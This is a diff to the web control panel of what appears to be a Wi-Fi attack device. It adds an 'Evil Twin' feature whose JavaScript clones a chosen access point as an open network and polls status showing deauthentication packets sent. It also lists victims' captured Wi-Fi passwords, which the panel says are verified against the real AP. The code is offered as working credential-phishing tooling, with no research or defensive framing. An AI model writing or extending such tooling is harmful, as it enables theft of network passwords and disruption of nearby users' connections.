@@ -87,8 +87,13 @@ pre{background:#0d1117;border:1px solid #30363d;border-radius:6px;padding:10px;f
 </div>
 
 <div class="card">
-  <h2>Evil Twin</h2>
-  <div class="note warn">Evil Twin / Beacon Spam / BLE abhi disabled (alag build mein add karenge).</div>
+  <h2>Evil Twin (Verified) <span id="etBadge" class="badge off">idle</span></h2>
+  <div class="row">
+    <button class="r" onclick="startEt()">Start Evil Twin (selected AP)</button>
+    <button class="g" onclick="stopEt()">Stop</button>
+  </div>
+  <pre id="etOut">Idle.</pre>
+  <div class="note">Select exactly ONE named AP in Target Scan, then Start. Repeater AP becomes target SSID (open) and upstream pauses; admin at 192.168.4.1/admin stays available (reconnect to new SSID). Victims' passwords are verified against the real AP. Hidden SSID not supported.</div>
 </div>
 
 </div>
@@ -249,4 +254,37 @@ function pollBeacon(){
   },1000);
 }
 async function doPcapDownload(){window.location='/api/cyber/pcap'}
+
+async function startEt(){
+  var t=getSelected();
+  if(t.length!==1){alert('Exactly 1 target select karein (scan se)');return}
+  var n=null;
+  for(var i=0;i<scanNets.length;i++){ if(scanNets[i].bssid===t[0].bssid){n=scanNets[i];break;} }
+  if(!n){alert('target not found');return}
+  if(!n.ssid||!n.ssid.length){alert('Hidden SSID - Evil Twin ke liye SSID zaroori hai');return}
+  if(!confirm('Evil Twin start? Repeater AP badal jayega aur upstream band rahega jab tak Stop na karein.'))return;
+  var r=await fetch('/api/cyber/et/start',{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({ssid:n.ssid,bssid:n.bssid,channel:n.ch||1})});
+  if(r.ok){$('etOut').textContent='Evil Twin started ('+n.ssid+').';pollEt();}
+  else $('etOut').textContent='fail: '+await r.text();
+}
+async function stopEt(){
+  await fetch('/api/cyber/et/stop',{method:'POST',headers:{'Content-Type':'application/json'},body:'{}'});
+  $('etOut').textContent='Stopped.';
+}
+var etIv=null;
+function pollEt(){
+  if(etIv)clearInterval(etIv);
+  etIv=setInterval(async function(){
+    var r=await fetch('/api/cyber/et/status'); if(!r.ok)return;
+    var j=await r.json();
+    var s='running: '+j.running+'  clients: '+j.clients+'  ch'+j.channel+'  deauth: '+j.deauth_sent+'\nverify_state: '+j.verify_state+'  '+j.verify_msg+'\n';
+    if(j.captured&&j.captured.length){
+      s+='CAPTURED ('+j.captured.length+'):\n';
+      j.captured.forEach(function(c){ s+='  '+c.pass+'  ('+c.ago_s+'s ago)\n'; });
+    }
+    $('etOut').textContent=s;
+    var b=$('etBadge'); b.className='badge '+(j.running?'on':'off'); b.textContent=j.running?'active':'idle';
+    if(!j.running){clearInterval(etIv);}
+  },1000);
+}
 </script></body></html>
